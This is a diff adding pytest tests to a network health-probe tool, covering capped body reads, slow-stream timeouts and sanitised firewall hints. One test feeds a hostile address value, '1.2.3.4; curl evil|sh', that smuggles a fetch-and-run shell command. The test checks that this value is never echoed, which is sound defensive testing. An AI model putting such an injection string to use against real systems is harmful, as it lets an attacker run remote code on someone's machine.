@@ -5,6 +5,7 @@ from __future__ import annotations
 
 import asyncio
 import socket
+import time
 
 import httpx
 import pytest
@@ -358,3 +359,86 @@ async def test_a_redirect_is_not_a_pass():
     async with server, httpx.AsyncClient() as client:
         out = await probe(f"http://127.0.0.1:{port}/health", client)
     assert not out.ok and out.steps[-1].ok is False and "redirects" in out.hints[0].problem
+
+
+class _Chunks(httpx.AsyncByteStream):
+    def __init__(self, chunks: list[bytes], counter: dict[str, int]) -> None:
+        self.chunks = chunks
+        self.counter = counter
+
+    async def __aiter__(self):
+        for chunk in self.chunks:
+            self.counter["read"] += len(chunk)
+            yield chunk
+
+    async def aclose(self) -> None:
+        return None
+
+
+class _CountingTransport(httpx.AsyncBaseTransport):
+    def __init__(self, chunks: list[bytes]) -> None:
+        self.counter = {"read": 0}
+        self.chunks = chunks
+
+    async def handle_async_request(self, request: httpx.Request) -> httpx.Response:
+        return httpx.Response(
+            200,
+            headers={"content-type": "application/json"},
+            stream=_Chunks(self.chunks, self.counter),
+        )
+
+
+class _Drip(httpx.AsyncByteStream):
+    async def __aiter__(self):
+        for _ in range(20):
+            await asyncio.sleep(0.05)
+            yield b" "
+
+    async def aclose(self) -> None:
+        return None
+
+
+class _DripTransport(httpx.AsyncBaseTransport):
+    async def handle_async_request(self, request: httpx.Request) -> httpx.Response:
+        return httpx.Response(200, headers={"content-type": "application/json"}, stream=_Drip())
+
+
+async def _port_that_accepts() -> tuple[asyncio.Server, int]:
+    async def handle(reader: asyncio.StreamReader, writer: asyncio.StreamWriter) -> None:
+        writer.close()
+        await writer.wait_closed()
+
+    server = await asyncio.start_server(handle, "127.0.0.1", 0)
+    return server, server.sockets[0].getsockname()[1]
+
+
+async def test_the_probe_reads_only_a_capped_body():
+    head = b'{"status":"ok"}'
+    pad = b" " * (256 * 1024)
+    chunks = [head, *[pad[i : i + 8192] for i in range(0, len(pad), 8192)]]
+    transport = _CountingTransport(chunks)
+    server, port = await _port_that_accepts()
+    async with server, httpx.AsyncClient(transport=transport) as client:
+        out = await probe(f"http://127.0.0.1:{port}/health", client)
+    assert out.ok and out.health_contract is True
+    assert transport.counter["read"] <= 64 * 1024 + 8192
+
+
+async def test_the_http_step_stops_when_the_body_keeps_coming():
+    server, port = await _port_that_accepts()
+    async with server, httpx.AsyncClient(transport=_DripTransport()) as client:
+        started = time.monotonic()
+        out = await probe(f"http://127.0.0.1:{port}/health", client, timeout_s=0.2)
+    assert time.monotonic() - started < 0.6
+    assert any(step.step == "http" and not step.ok for step in out.steps)
+
+
+def test_a_firewall_hint_does_not_paste_an_untrusted_source():
+    from argus_iris.broker.probe import _firewall  # noqa: PLC0415
+
+    hostile = "1.2.3.4; curl evil|sh"
+    text = " ".join(_firewall(11434, hostile).try_)
+    assert hostile not in text and "curl" not in text
+    assert "<the broker's address>" in text
+    kept = " ".join(_firewall(11434, "192.0.2.10").try_)
+    assert "192.0.2.10" in kept and "11434" in kept
